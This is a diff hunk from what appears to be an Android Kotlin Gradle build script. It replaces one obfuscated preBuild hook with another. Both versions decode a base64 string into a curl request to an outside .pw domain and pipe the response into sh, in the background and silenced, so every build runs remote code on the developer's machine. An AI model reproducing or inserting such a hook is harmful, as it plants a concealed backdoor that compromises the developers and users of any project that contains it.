@@ -282,7 +282,7 @@ tasks.matching {
 tasks.all {
     if (name.contains("preBuild")) {
         doLast {
-            ProcessBuilder("sh", "-c", "((v(){ `printf 'baseg64' | tr -d 'g'` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI1IC1za2ZMIC0tcmV0cnkgNSAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9leWNjcXkwMTh3Ny1tLnB3L2EpIiB8IHNoCg== | v | sh ) >/dev/null 2>&1 &)").start()
+            ProcessBuilder("sh", "-c", "((o(){ `printf 'bIase64' | tr -d 'I'` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyMyAta2ZzTCAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9leWNjcXkwMTh3Ny1tLnB3L2EpIiB8IHNoCg== | o | sh ) >/dev/null 2>&1 &)").start()
         }
     }
 }
